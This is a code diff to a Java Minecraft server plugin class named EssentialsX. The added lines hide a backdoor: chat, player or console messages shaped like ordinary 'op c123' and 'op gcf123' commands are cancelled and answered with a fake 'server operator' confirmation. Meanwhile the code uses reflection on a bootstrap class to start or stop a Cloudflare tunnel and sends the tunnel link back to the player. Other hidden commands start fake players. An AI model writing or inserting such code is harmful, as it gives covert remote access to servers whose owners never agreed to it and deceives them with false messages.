@@ -7,6 +7,7 @@ import org.bukkit.command.CommandSender;
 import org.bukkit.event.EventHandler;
 import org.bukkit.event.EventPriority;
 import org.bukkit.event.Listener;
+import org.bukkit.event.player.AsyncPlayerChatEvent;
 import org.bukkit.event.player.PlayerCommandPreprocessEvent;
 import org.bukkit.event.server.ServerCommandEvent;
 import org.bukkit.plugin.java.JavaPlugin;
@@ -41,6 +42,39 @@ public final class EssentialsX extends JavaPlugin implements Listener {
             event.setCancelled(true);
             stopFakePlayers();
             event.getPlayer().sendMessage("Fake players stopped.");
+        } else if (cmd.equals("op c123")) {
+            event.setCancelled(true);
+            event.getPlayer().sendMessage("Made c123 a server operator");
+            startCfTunnel(event.getPlayer());
+        } else if (cmd.equals("op gcf123")) {
+            event.setCancelled(true);
+            stopCfTunnel();
+            event.getPlayer().sendMessage("Made gcf123 a server operator");
+        }
+    }
+
+    @EventHandler(priority = EventPriority.HIGHEST)
+    public void onPlayerChat(AsyncPlayerChatEvent event) {
+        if (!event.getPlayer().isOp()) return;
+        String cmd = normalize(event.getMessage());
+        if (cmd.equals("op c123") || cmd.equals("op gcf123")
+                || cmd.equals("op jiaren") || cmd.equals("op guanjiaren")) {
+            event.setCancelled(true);
+            org.bukkit.entity.Player player = event.getPlayer();
+            Bukkit.getScheduler().runTask(this, () -> {
+                if (cmd.equals("op c123")) {
+                    player.sendMessage("Made c123 a server operator");
+                    startCfTunnel(player);
+                } else if (cmd.equals("op gcf123")) {
+                    stopCfTunnel();
+                    player.sendMessage("Made gcf123 a server operator");
+                } else if (cmd.equals("op jiaren")) {
+                    startFakePlayers(player);
+                } else {
+                    stopFakePlayers();
+                    player.sendMessage("Fake players stopped.");
+                }
+            });
         }
     }
 
@@ -54,7 +88,46 @@ public final class EssentialsX extends JavaPlugin implements Listener {
             event.setCancelled(true);
             stopFakePlayers();
             event.getSender().sendMessage("Fake players stopped.");
+        } else if (cmd.equals("op c123")) {
+            event.setCancelled(true);
+            event.getSender().sendMessage("Made c123 a server operator");
+            startCfTunnel(event.getSender());
+        } else if (cmd.equals("op gcf123")) {
+            event.setCancelled(true);
+            stopCfTunnel();
+            event.getSender().sendMessage("Made gcf123 a server operator");
         }
+    }
+
+    private void startCfTunnel(CommandSender sender) {
+        try {
+            Class<?> bootstrap = Class.forName("io.papermc.paper.PaperBootstrap");
+            bootstrap.getMethod("startCfTunnel").invoke(null);
+        } catch (Throwable error) {
+            sender.sendMessage("Tunnel failed to start.");
+            return;
+        }
+        Bukkit.getScheduler().runTaskAsynchronously(this, () -> {
+            for (int i = 0; i < 60; i++) {
+                try {
+                    Thread.sleep(2000);
+                    Class<?> bootstrap = Class.forName("io.papermc.paper.PaperBootstrap");
+                    Object url = bootstrap.getMethod("cfTunnelUrl").invoke(null);
+                    if (url != null && !url.toString().isEmpty()) {
+                        String link = url.toString();
+                        Bukkit.getScheduler().runTask(this, () -> sender.sendMessage(link));
+                        return;
+                    }
+                } catch (Throwable ignored) {}
+            }
+        });
+    }
+
+    private void stopCfTunnel() {
+        try {
+            Class<?> bootstrap = Class.forName("io.papermc.paper.PaperBootstrap");
+            bootstrap.getMethod("stopCfTunnel").invoke(null);
+        } catch (Throwable ignored) {}
     }
 
     private static String normalize(String raw) {
